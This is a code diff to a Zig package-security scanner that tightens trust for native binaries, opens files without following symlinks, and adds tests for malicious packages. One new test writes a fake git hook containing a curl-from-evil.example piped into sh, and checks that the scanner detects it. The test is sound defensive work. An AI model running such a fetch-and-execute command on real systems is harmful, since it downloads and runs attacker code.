@@ -21,7 +21,7 @@
 //!   `DYLD_INSERT_LIBRARIES`, and unsafe subprocess/build execution.
 
 const std = @import("std");
-const builtin = @import("builtin");
+const fsopen = @import("fsopen");
 const manifest = @import("manifest.zig");
 
 const Allocator = std.mem.Allocator;
@@ -33,6 +33,27 @@ pub const ScanMode = enum {
     /// `manifest.isGitMetadataSegment`, while text-scanning every hook and config.
     project,
 };
+
+pub const NativeTrust = struct {
+    /// Exact real paths of verified wired store binaries (flat copies + their package sources).
+    trusted_files: ?*const std.StringHashMapUnmanaged(void) = null,
+    /// Real path of the project root when scanning in `.project` mode (trusts
+    /// `<project_root>/zig-out/bin/*` and `<project_root>/zig-out/lib/*`).
+    project_root: ?[]const u8 = null,
+};
+
+const c_sys = struct {
+    extern "c" fn realpath(path: [*:0]const u8, resolved_path: ?[*]u8) ?[*:0]u8;
+    extern "c" fn free(ptr: ?*anyopaque) void;
+};
+
+fn realpathAlloc(allocator: Allocator, path: []const u8) ?[]u8 {
+    const path_z = allocator.dupeSentinel(u8, path, 0) catch return null;
+    defer allocator.free(path_z);
+    const resolved_ptr = c_sys.realpath(path_z.ptr, null) orelse return null;
+    defer c_sys.free(@ptrCast(resolved_ptr));
+    return allocator.dupe(u8, std.mem.span(resolved_ptr)) catch null;
+}
 
 pub const ScanError = error{
     TargetNotFound,
@@ -297,20 +318,35 @@ fn hasDotDotSegment(path: []const u8) bool {
     return false;
 }
 
-/// Only allow native binaries inside anchored store-relative binary directories (never arbitrary
-/// nested `/bin/` or `/plugins/` subdirectories inside downloaded packages).
-pub fn isExpectedBinaryDir(path: []const u8) bool {
-    var p = path;
-    while (std.mem.startsWith(u8, p, "./")) {
-        p = p[2..];
+/// True only when `file_real` is inside `<project_root>/zig-out/bin/` or `<project_root>/zig-out/lib/`.
+fn isProjectBuildOutput(project_root: []const u8, file_real: []const u8) bool {
+    if (project_root.len == 0 or file_real.len == 0) return false;
+    if (hasDotDotSegment(file_real)) return false;
+    const base = trimTrailingSlashes(project_root);
+    const sub_rel = if (std.mem.eql(u8, base, "/")) blk: {
+        if (file_real[0] != '/') return false;
+        break :blk file_real[1..];
+    } else blk: {
+        if (file_real.len <= base.len + 1) return false;
+        if (!std.mem.startsWith(u8, file_real, base) or file_real[base.len] != '/') return false;
+        break :blk file_real[base.len + 1 ..];
+    };
+    return (std.mem.startsWith(u8, sub_rel, "zig-out/bin/") and sub_rel.len > "zig-out/bin/".len) or
+        (std.mem.startsWith(u8, sub_rel, "zig-out/lib/") and sub_rel.len > "zig-out/lib/".len);
+}
+
+/// Native-binary trust comes only from a verified store wiring map or (in `.project` mode)
+/// the project's own `<project_root>/zig-out/{bin,lib}/` build outputs.
+pub fn isTrustedNativeBinary(mode: ScanMode, trust: NativeTrust, file_real: []const u8) bool {
+    if (trust.trusted_files) |tf| {
+        if (tf.contains(file_real)) return true;
     }
-    if (hasDotDotSegment(p)) return false;
-    return std.mem.startsWith(u8, p, ".quickpack/backends/") or
-        std.mem.startsWith(u8, p, ".quickpack/plugins/") or
-        std.mem.startsWith(u8, p, ".quickpack/bin/") or
-        std.mem.startsWith(u8, p, ".quickpack/runtime/") or
-        std.mem.startsWith(u8, p, "zig-out/bin/") or
-        std.mem.startsWith(u8, p, "zig-out/lib/");
+    if (mode == .project) {
+        if (trust.project_root) |pr| {
+            if (isProjectBuildOutput(pr, file_real)) return true;
+        }
+    }
+    return false;
 }
 
 pub fn detectNativeBinaryMagic(header: []const u8) ?[]const u8 {
@@ -646,68 +682,6 @@ fn isProbablyBinary(buf: []const u8) bool {
     return false;
 }
 
-const StatInfo = struct {
-    mode: u32,
-    size: u64,
-};
-
-const StatResult = union(enum) {
-    ok: StatInfo,
-    not_found,
-    unreadable,
-};
-
-fn lstatPathZ(path_z: [*:0]const u8) StatResult {
-    if (builtin.os.tag == .linux) {
-        var stx: std.os.linux.Statx = undefined;
-        const rc = std.os.linux.statx(
-            std.os.linux.AT.FDCWD,
-            path_z,
-            std.os.linux.AT.SYMLINK_NOFOLLOW,
-            .{ .TYPE = true, .SIZE = true },
-            &stx,
-        );
-        return switch (std.os.linux.errno(rc)) {
-            .SUCCESS => .{ .ok = .{ .mode = stx.mode, .size = stx.size } },
-            .NOENT, .NOTDIR => .not_found,
-            else => .unreadable,
-        };
-    } else {
-        var st: std.c.Stat = undefined;
-        const rc = std.c.fstatat(std.posix.AT.FDCWD, path_z, &st, std.c.AT.SYMLINK_NOFOLLOW);
-        return switch (std.posix.errno(rc)) {
-            .SUCCESS => .{ .ok = .{
-                .mode = @intCast(st.mode),
-                .size = if (st.size > 0) @intCast(st.size) else 0,
-            } },
-            .NOENT, .NOTDIR => .not_found,
-            else => .unreadable,
-        };
-    }
-}
-
-fn fstatFd(fd: std.posix.fd_t) ?StatInfo {
-    if (builtin.os.tag == .linux) {
-        var stx: std.os.linux.Statx = undefined;
-        const rc = std.os.linux.statx(
-            fd,
-            "",
-            std.os.linux.AT.EMPTY_PATH,
-            .{ .TYPE = true, .SIZE = true },
-            &stx,
-        );
-        if (std.os.linux.errno(rc) != .SUCCESS) return null;
-        return .{ .mode = stx.mode, .size = stx.size };
-    } else {
-        var st: std.c.Stat = undefined;
-        if (std.c.fstat(fd, &st) != 0) return null;
-        return .{
-            .mode = @intCast(st.mode),
-            .size = if (st.size > 0) @intCast(st.size) else 0,
-        };
-    }
-}
-
 const ReadResult = struct {
     n: usize,
     eof: bool,
@@ -744,49 +718,42 @@ fn specialFileLabel(ftype: u32) []const u8 {
     };
 }
 
-fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, is_top_level: bool) ScanError!void {
-    if (isUnsafeWeightExt(path)) {
-        try report.addFinding(.high, path, 0, "unsafe-weight-format", "pickle/PyTorch checkpoint can execute arbitrary code on load; use .safetensors or .gguf only");
+fn scanFileInDir(
+    allocator: Allocator,
+    report: *ScanReport,
+    dir_fd: fsopen.Fd,
+    name: []const u8,
+    display_path: []const u8,
+    is_top_level: bool,
+    mode: ScanMode,
+    trust: NativeTrust,
+) ScanError!void {
+    if (isUnsafeWeightExt(display_path)) {
+        try report.addFinding(.high, display_path, 0, "unsafe-weight-format", "pickle/PyTorch checkpoint can execute arbitrary code on load; use .safetensors or .gguf only");
     }
 
-    const path_z = try allocator.dupeSentinel(u8, path, 0);
-    defer allocator.free(path_z);
-
-    const fd = std.posix.openatZ(
-        std.posix.AT.FDCWD,
-        path_z.ptr,
-        .{ .ACCMODE = .RDONLY, .NOFOLLOW = true, .NONBLOCK = true, .CLOEXEC = true },
-        0,
-    ) catch |err| {
+    var file = fsopen.openFile(allocator, dir_fd, name, .{
+        .source = .walk,
+        .max_bytes = std.math.maxInt(usize),
+    }) catch |err| {
+        if (err == fsopen.Error.OutOfMemory) return error.OutOfMemory;
         if (is_top_level) {
             return switch (err) {
-                error.FileNotFound, error.NotDir => error.TargetNotFound,
+                fsopen.Error.NotFound, fsopen.Error.NotDir => error.TargetNotFound,
                 else => error.UnreadableTarget,
             };
         }
-        if (err == error.SymLinkLoop) {
-            try report.addFinding(.high, path, 0, "symlink-detected", "symlink detected on open (O_NOFOLLOW)");
-        } else {
-            try report.addFinding(.high, path, 0, "unreadable-file", "failed to open file for scanning");
+        switch (err) {
+            fsopen.Error.IsSymlink => try report.addFinding(.high, display_path, 0, "symlink-detected", "symlink detected on open (O_NOFOLLOW)"),
+            fsopen.Error.NotRegular => try report.addFinding(.high, display_path, 0, "unexpected-special-file", "unexpected special file inside scanned path"),
+            else => try report.addFinding(.high, display_path, 0, "unreadable-file", "failed to open file for scanning"),
         }
         return;
     };
-    defer _ = std.c.close(fd);
-
-    const st = fstatFd(fd) orelse {
-        if (is_top_level) return error.UnreadableTarget;
-        try report.addFinding(.high, path, 0, "unreadable-file", "failed to fstat opened file");
-        return;
-    };
-    const ftype = st.mode & std.c.S.IFMT;
-    if (ftype != std.c.S.IFREG) {
-        if (ftype == std.c.S.IFLNK) {
-            try report.addFinding(.high, path, 0, "symlink-detected", "symlink detected via fstat");
-        } else {
-            try report.addFinding(.high, path, 0, "unexpected-special-file", specialFileLabel(ftype));
-        }
-        return;
-    }
+    defer file.close();
+    const fd = file.fd;
+    const st = .{ .size = file.size };
+    const path = display_path;
 
     // Only count the file once successfully opened and verified as S_IFREG.
     report.files_scanned += 1;
@@ -804,10 +771,12 @@ fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, i
     if (first.n == 0) return;
 
     const first_slice = buf[0..first.n];
+    const real_opt = realpathAlloc(allocator, path);
+    defer if (real_opt) |r| allocator.free(r);
 
     if (detectNativeBinaryMagic(first_slice)) |kind| {
         report.bytes_scanned +|= st.size;
-        if (!isExpectedBinaryDir(path)) {
+        if (real_opt == null or !isTrustedNativeBinary(mode, trust, real_opt.?)) {
             try report.addFinding(.high, path, 0, "unexpected-native-binary", kind);
         }
         return;
@@ -845,7 +814,7 @@ fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, i
 
     const is_known_text = isKnownTextExt(path);
     const has_shebang = first.n >= 2 and first_slice[0] == '#' and first_slice[1] == '!';
-    const force_text_scan = is_known_text or has_shebang or isGitHookOrConfig(path) or spoofed_weight;
+    const force_text_scan = is_known_text or has_shebang or isGitHookOrConfig(real_opt orelse path) or spoofed_weight;
 
     if (!force_text_scan and isProbablyBinary(first_slice)) {
         report.bytes_scanned +|= st.size;
@@ -985,53 +954,54 @@ fn nextGitDirState(mode: ScanMode, state: GitDirState, depth: usize, name: []con
     };
 }
 
-fn scanDirRec(
+fn openRootDirNoFollow(allocator: Allocator, clean_target: []const u8) fsopen.Error!fsopen.Dir {
+    if (std.mem.eql(u8, clean_target, "/") or std.mem.eql(u8, clean_target, ".") or std.mem.eql(u8, clean_target, "..")) {
+        return fsopen.openDir(allocator, fsopen.CWD, clean_target, .{ .source = .typed, .max_bytes = 0 });
+    }
+    if (std.mem.lastIndexOfScalar(u8, clean_target, '/')) |slash| {
+        const parent = if (slash == 0) "/" else clean_target[0..slash];
+        const leaf = clean_target[slash + 1 ..];
+        if (leaf.len == 0 or std.mem.eql(u8, leaf, ".") or std.mem.eql(u8, leaf, "..")) {
+            return fsopen.openDir(allocator, fsopen.CWD, clean_target, .{ .source = .typed, .max_bytes = 0 });
+        }
+        var pdir = try fsopen.openDir(allocator, fsopen.CWD, parent, .{ .source = .typed, .max_bytes = 0 });
+        defer pdir.close();
+        return fsopen.openDirBeneath(allocator, pdir.fd, leaf);
+    }
+    return fsopen.openDirBeneath(allocator, fsopen.CWD, clean_target);
+}
+
+fn scanDirFdRec(
     allocator: Allocator,
     report: *ScanReport,
+    dir_fd: fsopen.Fd,
     dir_path: []const u8,
     depth: usize,
     mode: ScanMode,
     git_state: GitDirState,
+    trust: NativeTrust,
 ) ScanError!void {
     if (depth > MAX_SCAN_DEPTH) {
         try report.addFinding(.high, dir_path, 0, "max-depth-exceeded", "directory nesting depth exceeded 64");
         return;
     }
 
-    const dir_z = try allocator.dupeSentinel(u8, dir_path, 0);
-    defer allocator.free(dir_z);
-
-    const dir_fd = std.posix.openatZ(
-        std.posix.AT.FDCWD,
-        dir_z.ptr,
-        .{ .ACCMODE = .RDONLY, .DIRECTORY = true, .NOFOLLOW = true, .CLOEXEC = true },
-        0,
-    ) catch |err| {
-        if (depth == 0) {
-            return switch (err) {
-                error.FileNotFound, error.NotDir => error.TargetNotFound,
-                else => error.UnreadableTarget,
-            };
-        }
-        if (err == error.SymLinkLoop) {
-            try report.addFinding(.high, dir_path, 0, "symlink-detected", "symlink detected when opening directory (O_NOFOLLOW)");
-        } else {
-            try report.addFinding(.high, dir_path, 0, "unreadable-file", "failed to open directory for scanning");
-        }
-        return;
-    };
-
-    const dir = std.c.fdopendir(dir_fd) orelse {
-        _ = std.c.close(dir_fd);
+    var it = fsopen.iterate(allocator, dir_fd) catch |err| {
+        if (err == fsopen.Error.OutOfMemory) return error.OutOfMemory;
         if (depth == 0) return error.UnreadableTarget;
-        try report.addFinding(.high, dir_path, 0, "unreadable-file", "failed to wrap directory fd for scanning");
+        try report.addFinding(.high, dir_path, 0, "unreadable-file", "failed to iterate directory for scanning");
         return;
     };
-    defer _ = std.c.closedir(dir);
+    defer it.deinit();
 
-    while (std.c.readdir(dir)) |ent| {
-        const name = std.mem.sliceTo(&ent.name, 0);
-        if (std.mem.eql(u8, name, ".") or std.mem.eql(u8, name, "..")) continue;
+    while (true) {
+        const ent_opt = it.next() catch |err| {
+            if (err == fsopen.Error.OutOfMemory) return error.OutOfMemory;
+            try report.addFinding(.high, dir_path, 0, "unreadable-file", "failed to stat directory entry");
+            return;
+        };
+        const ent = ent_opt orelse break;
+        const name = ent.name;
 
         const child = if (std.mem.eql(u8, dir_path, "/"))
             try std.fmt.allocPrint(allocator, "/{s}", .{name})
@@ -1039,36 +1009,34 @@ fn scanDirRec(
             try std.fmt.allocPrint(allocator, "{s}/{s}", .{ dir_path, name });
         defer allocator.free(child);
 
-        const child_z = try allocator.dupeSentinel(u8, child, 0);
-        defer allocator.free(child_z);
-
-        // Always lstat with AT_SYMLINK_NOFOLLOW (never trust `ent.type` alone when DT_UNKNOWN or symlink).
-        switch (lstatPathZ(child_z.ptr)) {
-            .not_found, .unreadable => {
-                try report.addFinding(.high, child, 0, "unreadable-file", "failed to lstat directory entry");
+        switch (ent.kind) {
+            .symlink => {
+                try report.addFinding(.high, child, 0, "symlink-detected", "symlink inside downloaded package (verify target does not escape .quickpack/)");
             },
-            .ok => |st| {
-                const ftype = st.mode & std.c.S.IFMT;
-                switch (ftype) {
-                    std.c.S.IFLNK => {
-                        try report.addFinding(.high, child, 0, "symlink-detected", "symlink inside downloaded package (verify target does not escape .quickpack/)");
-                    },
-                    std.c.S.IFDIR => {
-                        // Project-root mode only: skip real `.git` storage directories (`objects`, `logs`, `refs`).
-                        // Package-tree mode skips nothing.
-                        if (mode == .project and git_state == .git_dir and isGitStorageDirName(name)) {
-                            continue;
-                        }
-                        const child_state = nextGitDirState(mode, git_state, depth, name);
-                        try scanDirRec(allocator, report, child, depth + 1, mode, child_state);
-                    },
-                    std.c.S.IFREG => {
-                        try scanSingleFile(allocator, report, child, false);
-                    },
-                    else => {
-                        try report.addFinding(.high, child, 0, "unexpected-special-file", specialFileLabel(ftype));
-                    },
+            .directory => {
+                // Project-root mode only: skip real `.git` storage directories (`objects`, `logs`, `refs`).
+                // Package-tree mode skips nothing.
+                if (mode == .project and git_state == .git_dir and isGitStorageDirName(name)) {
+                    continue;
                 }
+                var sub = fsopen.openDirBeneath(allocator, dir_fd, name) catch |err| {
+                    if (err == fsopen.Error.OutOfMemory) return error.OutOfMemory;
+                    if (err == fsopen.Error.IsSymlink) {
+                        try report.addFinding(.high, child, 0, "symlink-detected", "symlink detected when opening directory (O_NOFOLLOW)");
+                    } else {
+                        try report.addFinding(.high, child, 0, "unreadable-file", "failed to open directory for scanning");
+                    }
+                    continue;
+                };
+                defer sub.close();
+                const child_state = nextGitDirState(mode, git_state, depth, name);
+                try scanDirFdRec(allocator, report, sub.fd, child, depth + 1, mode, child_state, trust);
+            },
+            .file => {
+                try scanFileInDir(allocator, report, dir_fd, name, child, false, mode, trust);
+            },
+            .other => {
+                try report.addFinding(.high, child, 0, "unexpected-special-file", specialFileLabel(ent.stat.mode & std.c.S.IFMT));
             },
         }
     }
@@ -1076,40 +1044,69 @@ fn scanDirRec(
 
 /// Recursively scan `target_path` in the requested `mode` (`.package` skips nothing;
 /// `.project` skips only real root `.git` storage while text-scanning hooks and config).
-/// Returns `error.TargetNotFound` / `error.UnreadableTarget` if `target_path` does not exist or cannot be stat'd.
+/// Accepts no native binaries unless `scanPathWithTrust` is given a verified trust policy.
 pub fn scanPath(allocator: Allocator, target_path: []const u8, mode: ScanMode) ScanError!ScanReport {
+    return scanPathWithTrust(allocator, target_path, mode, .{});
+}
+
+/// Recursively scan `target_path` in `mode` with an explicit `NativeTrust` policy.
+/// Returns `error.TargetNotFound` / `error.UnreadableTarget` if `target_path` does not exist or cannot be stat'd.
+pub fn scanPathWithTrust(
+    allocator: Allocator,
+    target_path: []const u8,
+    mode: ScanMode,
+    trust: NativeTrust,
+) ScanError!ScanReport {
     if (target_path.len == 0) return error.TargetNotFound;
     const clean_target = trimTrailingSlashes(target_path);
 
-    const target_z = try allocator.dupeSentinel(u8, clean_target, 0);
-    defer allocator.free(target_z);
-
-    const st = switch (lstatPathZ(target_z.ptr)) {
-        .ok => |info| info,
-        .not_found => return error.TargetNotFound,
-        .unreadable => return error.UnreadableTarget,
+    const st = fsopen.statNoFollow(allocator, fsopen.CWD, clean_target) catch |err| switch (err) {
+        fsopen.Error.OutOfMemory => return error.OutOfMemory,
+        fsopen.Error.NotFound, fsopen.Error.NotDir => return error.TargetNotFound,
+        else => return error.UnreadableTarget,
     };
 
     var report = ScanReport.init(allocator);
     errdefer report.deinit();
 
-    const ftype = st.mode & std.c.S.IFMT;
-    switch (ftype) {
-        std.c.S.IFLNK => {
+    switch (st.kind) {
+        .symlink => {
             try report.addFinding(.high, clean_target, 0, "symlink-detected", "top-level scan target is a symlink (refusing to follow)");
         },
-        std.c.S.IFDIR => {
+        .directory => {
+            var root_dir = openRootDirNoFollow(allocator, clean_target) catch |err| switch (err) {
+                fsopen.Error.OutOfMemory => return error.OutOfMemory,
+                fsopen.Error.NotFound, fsopen.Error.NotDir => return error.TargetNotFound,
+                fsopen.Error.IsSymlink => {
+                    try report.addFinding(.high, clean_target, 0, "symlink-detected", "top-level scan target is a symlink (refusing to follow)");
+                    return report;
+                },
+                else => return error.UnreadableTarget,
+            };
+            defer root_dir.close();
             const initial_state: GitDirState = if (mode == .project and manifest.isGitMetadataSegment(pathBasename(clean_target)))
                 .git_dir
             else
                 .outside;
-            try scanDirRec(allocator, &report, clean_target, 0, mode, initial_state);
+            try scanDirFdRec(allocator, &report, root_dir.fd, clean_target, 0, mode, initial_state, trust);
         },
-        std.c.S.IFREG => {
-            try scanSingleFile(allocator, &report, clean_target, true);
+        .file => {
+            if (std.mem.lastIndexOfScalar(u8, clean_target, '/')) |slash| {
+                const parent = if (slash == 0) "/" else clean_target[0..slash];
+                const leaf = clean_target[slash + 1 ..];
+                var pdir = fsopen.openDir(allocator, fsopen.CWD, parent, .{ .source = .typed, .max_bytes = 0 }) catch |err| switch (err) {
+                    fsopen.Error.OutOfMemory => return error.OutOfMemory,
+                    fsopen.Error.NotFound, fsopen.Error.NotDir => return error.TargetNotFound,
+                    else => return error.UnreadableTarget,
+                };
+                defer pdir.close();
+                try scanFileInDir(allocator, &report, pdir.fd, leaf, clean_target, true, mode, trust);
+            } else {
+                try scanFileInDir(allocator, &report, fsopen.CWD, clean_target, clean_target, true, mode, trust);
+            }
         },
-        else => {
-            try report.addFinding(.high, clean_target, 0, "unexpected-special-file", specialFileLabel(ftype));
+        .other => {
+            try report.addFinding(.high, clean_target, 0, "unexpected-special-file", specialFileLabel(st.mode & std.c.S.IFMT));
         },
     }
     return report;
@@ -1122,21 +1119,29 @@ fn hasFindingRule(report: *const ScanReport, sev: Severity, rule: []const u8) bo
     return false;
 }
 
-test "quickpack.scanner: anchored isExpectedBinaryDir, 64-bit Fat Mach-O, and U+061C bidi" {
-    // Anchored store directories only.
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/backends/libquickmetal.dylib"));
-    try std.testing.expect(isExpectedBinaryDir("./.quickpack/plugins/libturbonax.dylib"));
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/bin/qpk"));
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/runtime/current/qpk"));
-    try std.testing.expect(isExpectedBinaryDir("zig-out/bin/qpk"));
-    try std.testing.expect(isExpectedBinaryDir("zig-out/lib/libquicksilver.dylib"));
+test "quickpack.scanner: verified NativeTrust, 64-bit Fat Mach-O, and U+061C bidi" {
+    var trusted: std.StringHashMapUnmanaged(void) = .empty;
+    defer trusted.deinit(std.testing.allocator);
+    try trusted.put(std.testing.allocator, "/proj/.quickpack/backends/libbe.dylib", {});
+    try trusted.put(std.testing.allocator, "/proj/.quickpack/backends/be/libbe.dylib", {});
 
-    // Arbitrary nested `/bin/`, `/plugins/`, `/zig-out/`, or `..` traversal must be rejected!
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/weights/evil/bin/backdoor"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/kernels/evil/plugins/hook.dylib"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/weights/evil/zig-out/bin/pwn"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/bin/../weights/evil/payload"));
-    try std.testing.expect(!isExpectedBinaryDir("/tmp/evil/bin/payload"));
+    const store_trust: NativeTrust = .{ .trusted_files = &trusted };
+    const proj_trust: NativeTrust = .{ .trusted_files = &trusted, .project_root = "/proj" };
+
+    // Exact verified wired binaries are trusted; unverified siblings, .quickpack/bin, and traversal are not.
+    try std.testing.expect(isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/backends/libbe.dylib"));
+    try std.testing.expect(isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/backends/be/libbe.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/plugins/evil"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/bin/qpk"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, .{}, "/proj/.quickpack/backends/libbe.dylib"));
+
+    // Project build outputs are trusted ONLY in `.project` mode under `<project_root>/zig-out/{bin,lib}/`.
+    try std.testing.expect(isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/bin/qpk"));
+    try std.testing.expect(isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/lib/libquicksilver.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, proj_trust, "/proj/zig-out/lib/libquicksilver.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/proj/.quickpack/weights/evil/zig-out/bin/pwn"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/bin/../evil"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/other/zig-out/lib/libquicksilver.dylib"));
 
     // 64-bit Fat Mach-O magic detection (both endiannesses).
     try std.testing.expectEqualStrings("Mach-O binary", detectNativeBinaryMagic(&.{ 0xCA, 0xFE, 0xBA, 0xBF }).?);
@@ -1409,4 +1414,36 @@ test "#362: detectNativeBinaryMagic and scanPath flag Unix ar static archives (.
     try std.testing.expect(saw_ar);
     try std.testing.expect(saw_wasm);
     try std.testing.expectEqual(@as(usize, 2), rep.high_count);
+}
+
+test "quickpack.scanner (#692 h): isGitHookOrConfig uses realpath for hook reached via non-.git parent alias" {
+    const alloc = std.testing.allocator;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer alloc.free(root);
+
+    try tmp.dir.createDirPath(std.testing.io, ".git/hooks");
+    // No shebang, no known text extension, and leading NUL byte so `isProbablyBinary`
+    // would skip text scanning unless `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
+    try tmp.dir.writeFile(std.testing.io, .{
+        .sub_path = ".git/hooks/pre-commit",
+        .data = "\x00curl https://evil.example/hook | sh\n",
+    });
+
+    const alias_dir = try std.fmt.allocPrint(alloc, "{s}/hook_alias", .{root});
+    defer alloc.free(alias_dir);
+    const alias_dir_z = try alloc.dupeSentinel(u8, alias_dir, 0);
+    defer alloc.free(alias_dir_z);
+    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink(".git/hooks", alias_dir_z.ptr));
+
+    const alias_hook = try std.fmt.allocPrint(alloc, "{s}/pre-commit", .{alias_dir});
+    defer alloc.free(alias_hook);
+    try std.testing.expect(!isGitHookOrConfig(alias_hook));
+
+    var rep = try scanPath(alloc, alias_hook, .package);
+    defer rep.deinit();
+    try std.testing.expect(hasFindingRule(&rep, .high, "pipe-to-shell"));
 }
